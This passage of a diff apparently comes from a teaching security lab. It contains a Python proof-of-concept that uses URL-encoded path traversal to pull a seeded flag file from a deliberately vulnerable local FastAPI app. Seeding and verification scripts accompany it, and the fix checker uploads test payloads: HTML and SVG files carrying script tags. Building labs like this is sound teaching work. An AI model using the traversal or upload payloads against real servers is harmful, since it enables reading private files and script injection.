+      DATABASE_URL: postgresql+psycopg2://labuser:labpass@db:5432/labdb
+      STUDENT_ID: ${STUDENT_ID:-changeme}
+      ADMIN_API_KEY: ${ADMIN_API_KEY:-change-me-admin-key}
+      SECRET_FLAG_PATH: /data/secret.flag
+    ports:
+      - "127.0.0.1:8000:8000"   # localhost only: this app is deliberately vulnerable
+    volumes:
+      - flagdata:/data
+      - uploads:/app/storage
+
+volumes:
+  pgdata:
+  flagdata:
+  uploads:
+
+
+==================================================================
+FILE: exploits/exploit_path_traversal.py
+==================================================================
+#!/usr/bin/env python3
+"""
+exploit_path_traversal.py — Lab 1 proof of concept (standard library only).
+
+Bug: GET /vulnerable/files/{filename:path} joins the client's filename onto
+/app/storage/vulnerable with no containment check. Three "../" segments climb
+to "/", then "data/secret.flag" reaches the seeded flag.
+
+The slashes are sent percent-encoded (%2F) so the HTTP client does not
+collapse the "../" segments before they reach the server; the server then
+decodes them and the path join follows them.
+
+Usage:
+  python3 exploits/exploit_path_traversal.py                      # vulnerable
+  python3 exploits/exploit_path_traversal.py --target fixed       # should fail
+Exit 0 = flag captured, 1 = no flag.
+"""
+import argparse
+import re
+import sys
+import urllib.error
+import urllib.parse
+import urllib.request
+
+PAYLOAD = "../../../data/secret.flag"
+FLAG_RE = re.compile(r"FLAG-[A-Za-z0-9_]+-[0-9a-f]{16}")
+
+
+def main() -> int:
+    ap = argparse.ArgumentParser()
+    ap.add_argument("--base-url", default="http://localhost:8000")
+    ap.add_argument("--target", choices=["vulnerable", "fixed"], default="vulnerable")
+    args = ap.parse_args()
+
+    url = f"{args.base_url}/{args.target}/files/{urllib.parse.quote(PAYLOAD, safe='')}"
+    print(f">>> GET {url}")
+    print(f">>> decoded path: /{args.target}/files/{PAYLOAD}")
+
+    try:
+        with urllib.request.urlopen(url, timeout=10) as r:
+            status, body = r.status, r.read().decode(errors="replace")
+            ctype = r.headers.get("content-type")
+    except urllib.error.HTTPError as e:
+        status, body, ctype = e.code, e.read().decode(errors="replace"), e.headers.get("content-type")
+    except urllib.error.URLError as e:
+        print(f"!!! cannot reach {args.base_url}: {e.reason}")
+        return 2
+
+    print(f"<<< HTTP {status}  content-type: {ctype}")
+    print(f"<<< body: {body.strip()[:200]}")
+
+    m = FLAG_RE.search(body) if status == 200 else None
+    if m:
+        print(f"\nFLAG CAPTURED: {m.group(0)}")
+        return 0
+    print("\nno flag: request was refused or the file was not reachable")
+    return 1
+
+
+if __name__ == "__main__":
+    sys.exit(main())
+
+
+==================================================================
+FILE: requirements.txt
+==================================================================
+fastapi==0.115.6
+uvicorn[standard]==0.34.0
+python-multipart==0.0.20
+SQLAlchemy==2.0.36
+psycopg2-binary==2.9.10
+pydantic-settings==2.7.1
+Pillow==11.1.0
+filetype==1.2.0
+
+
+==================================================================
+FILE: scripts/seed_flag.py
+==================================================================
+#!/usr/bin/env python3
+"""
+seed_flag.py — create this instance's unique flag.
+
+Format: FLAG-{STUDENT_ID}-{16 random hex chars}
+Written to:
+  1. SECRET_FLAG_PATH (default /data/secret.flag), outside the upload root.
+     Only the vulnerable endpoint's traversal bug can reach it.
+  2. Postgres table `secrets`, used by /admin/flag-integrity. The plaintext
+     is never returned over HTTP, only its SHA-256.
+
+Run:  docker compose exec app python scripts/seed_flag.py
+Each run rotates the flag.
+"""
+import hashlib
+import os
+import secrets
+import sys
+from pathlib import Path
+
+sys.path.insert(0, str(Path(__file__).resolve().parent.parent))
+
+from app.config import settings  # noqa: E402
+from app.db import Base, SessionLocal, engine, wait_for_db  # noqa: E402
+from app.models import Secret  # noqa: E402
+
+
+def main() -> None:
+    student_id = settings.student_id
+    if student_id == "changeme":
+        print("[seed] WARNING: STUDENT_ID is not set; using 'changeme'. Set it in .env.")
+
+    flag = f"FLAG-{student_id}-{secrets.token_hex(8)}"
+    digest = hashlib.sha256(flag.encode()).hexdigest()
+
+    path = Path(settings.secret_flag_path)
+    path.parent.mkdir(parents=True, exist_ok=True)
+    path.write_text(flag + "\n")
+    os.chmod(path, 0o640)
+
+    wait_for_db()
+    Base.metadata.create_all(bind=engine)
+    with SessionLocal() as db:
+        row = db.query(Secret).filter_by(label="primary").first()
+        if row:
+            row.flag, row.flag_sha256 = flag, digest
+        else:
+            db.add(Secret(label="primary", flag=flag, flag_sha256=digest))
+        db.commit()
+
+    print(f"[seed] flag file : {path}")
+    print(f"[seed] flag      : {flag}")
+    print(f"[seed] sha256    : {digest}")
+
+
+if __name__ == "__main__":
+    main()
+
+
+==================================================================
+FILE: scripts/verify_exploit.sh
+==================================================================
+#!/usr/bin/env bash
+# verify_exploit.sh — PASS only if the exploit retrieves the flag from the
+# vulnerable endpoint AND it equals the flag seeded inside the container.
+set -uo pipefail
+cd "$(dirname "$0")/.."
+
+BASE_URL="${BASE_URL:-http://localhost:8000}"
+LOG="evidence/verify_exploit_$(date +%Y%m%d_%H%M%S).log"
+mkdir -p evidence
+
+{
+  echo "== verify_exploit  $(date -Is)  target=$BASE_URL/vulnerable"
+  out=$(python3 exploits/exploit_path_traversal.py --base-url "$BASE_URL" --target vulnerable 2>&1)
+  rc=$?
+  echo "$out"
+
+  captured=$(grep -o 'FLAG-[A-Za-z0-9_]*-[0-9a-f]\{16\}' <<<"$out" | tail -1)
+  expected=$(docker compose exec -T app cat /data/secret.flag 2>/dev/null | tr -d '[:space:]')
+
+  echo "captured: ${captured:-<none>}"
+  echo "expected: ${expected:-<unreadable>}"
+  if [[ $rc -eq 0 && -n "$captured" && "$captured" == "$expected" ]]; then
+    echo "RESULT: PASS: vulnerable endpoint leaks the seeded flag"
+    exit 0
+  fi
+  echo "RESULT: FAIL: exploit rc=$rc"
+  exit 1
+} 2>&1 | tee "$LOG"
+rc=${PIPESTATUS[0]}
+echo "evidence saved to $LOG"
+exit "$rc"
+
+
+==================================================================
+FILE: scripts/verify_fix.sh
+==================================================================
+#!/usr/bin/env bash
+# verify_fix.sh — PASS only if, against the fixed endpoint:
+#   1. the same traversal exploit gets no flag
+#   2. a spoofed upload (HTML claiming image/png) is rejected
+#   3. an SVG upload is rejected
+#   4. a real PNG still uploads and downloads (functionality kept)
+#   5. the download carries attachment + nosniff headers
+set -uo pipefail
+cd "$(dirname "$0")/.."
+
+BASE_URL="${BASE_URL:-http://localhost:8000}"
+LOG="evidence/verify_fix_$(date +%Y%m%d_%H%M%S).log"
+TMP="$(mktemp -d)"; trap 'rm -rf "$TMP"' EXIT
+mkdir -p evidence
+
+fails=0
+check() { if [[ "$2" == "$3" ]]; then echo "  ok   $1 (got $2)"; else echo "  FAIL $1 (expected $3, got $2)"; fails=$((fails+1)); fi; }
+
+{
+  echo "== verify_fix  $(date -Is)  target=$BASE_URL/fixed"
+
+  echo "[1] traversal exploit against /fixed"
+  python3 exploits/exploit_path_traversal.py --base-url "$BASE_URL" --target fixed >"$TMP/x.log" 2>&1
+  sed 's/^/     /' "$TMP/x.log"
+  if grep -q "FLAG CAPTURED" "$TMP/x.log"; then check "no flag leaked" "leaked" "blocked"; else check "no flag leaked" "blocked" "blocked"; fi
+
+  echo "[2] spoofed upload: HTML body, claimed image/png"
+  printf '<html><script>alert(1)</script></html>' > "$TMP/evil.png"
+  code=$(curl -s -o /dev/null -w '%{http_code}' -F "file=@$TMP/evil.png;type=image/png" "$BASE_URL/fixed/upload")
+  check "spoofed type rejected" "$code" "400"
+
+  echo "[3] SVG upload"
+  printf '<svg xmlns="http://www.w3.org/2000/svg"><script>alert(1)</script></svg>' > "$TMP/x.svg"
+  code=$(curl -s -o /dev/null -w '%{http_code}' -F "file=@$TMP/x.svg;type=image/svg+xml" "$BASE_URL/fixed/upload")
+  check "svg rejected" "$code" "400"
+
+  echo "[4] legitimate PNG round-trip"
+  python3 - "$TMP/ok.png" <<'PY'
+import struct, sys, zlib
+w = h = 8
+raw = b"".join(b"\x00" + b"\xcc\x22\x22" * w for _ in range(h))
+chunk = lambda t, d: struct.pack(">I", len(d)) + t + d + struct.pack(">I", zlib.crc32(t + d))
+open(sys.argv[1], "wb").write(b"\x89PNG\r\n\x1a\n" + chunk(b"IHDR", struct.pack(">IIBBBBB", w, h, 8, 2, 0, 0, 0))
+                              + chunk(b"IDAT", zlib.compress(raw)) + chunk(b"IEND", b""))
+PY
+  resp=$(curl -s -F "file=@$TMP/ok.png;type=image/png" "$BASE_URL/fixed/upload")
+  echo "     upload response: $resp"
+  id=$(python3 -c 'import json,sys; print(json.loads(sys.argv[1]).get("id",""))' "$resp" 2>/dev/null)
+  [[ -n "$id" ]] && check "upload accepted" "yes" "yes" || check "upload accepted" "no" "yes"
+  code=$(curl -s -D "$TMP/h" -o "$TMP/dl.png" -w '%{http_code}' "$BASE_URL/fixed/files/$id")
+  check "download works" "$code" "200"
+  check "downloaded file is PNG" "$(head -c 8 "$TMP/dl.png" | od -An -tx1 | tr -d ' \n')" "89504e470d0a1a0a"
+
+  echo "[5] response headers"
+  grep -qi '^content-disposition: attachment' "$TMP/h" && check "attachment" yes yes || check "attachment" no yes
+  grep -qi '^x-content-type-options: nosniff' "$TMP/h" && check "nosniff" yes yes || check "nosniff" no yes
+
+  if [[ $fails -eq 0 ]]; then echo "RESULT: PASS: exploit blocked, functionality intact"; exit 0; fi
+  echo "RESULT: FAIL: $fails check(s) failed"; exit 1
+} 2>&1 | tee "$LOG"
+rc=${PIPESTATUS[0]}
+echo "evidence saved to $LOG"
+exit "$rc"
